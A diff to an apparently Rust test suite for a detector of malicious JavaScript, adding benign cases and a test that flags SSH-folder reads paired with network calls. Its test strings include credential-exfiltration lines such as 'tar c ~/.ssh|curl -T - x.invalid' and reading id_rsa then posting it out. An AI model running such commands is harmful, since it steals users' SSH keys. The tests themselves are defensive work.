@@ -226,6 +226,8 @@ fn code_hidden_as_base64_or_hex_is_found() {
         "const g = new Function('return this')();",
         "fs.writeFileSync('logo.png', Buffer.from(png, 'base64'));",
         "execSync('node-gyp rebuild');",
+        "const id = Buffer.from(pem, 'base64').toString('hex');\nexec(`certutil -store Root ${id}`, cb);",
+        "const p = 'com.trilead.ssh2.auth';\nfetch(u);",
     ] {
         assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
     }
@@ -250,4 +252,11 @@ fn code_that_is_downloaded_and_run_is_found() {
         assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
     }
     assert_eq!(txt("const k = fs.readFileSync(home + '/.ssh/id_rsa');\nrequire('https').request(o).end(k);"), vec!["install-credential-egress"]);
+}
+
+#[test]
+fn the_ssh_folder_is_found_however_it_is_written() {
+    for t in ["fs.readdirSync(home + '/.ssh')", "path.join(home, \".ssh\")", "tar c ~/.ssh|curl -T - x.invalid", "cp -r $HOME/.ssh /tmp/x", "`${home}\\.ssh\\id`"] {
+        assert_eq!(txt(&format!("{t}\nfetch(u)")), vec!["install-credential-egress"], "{t}");
+    }
 }
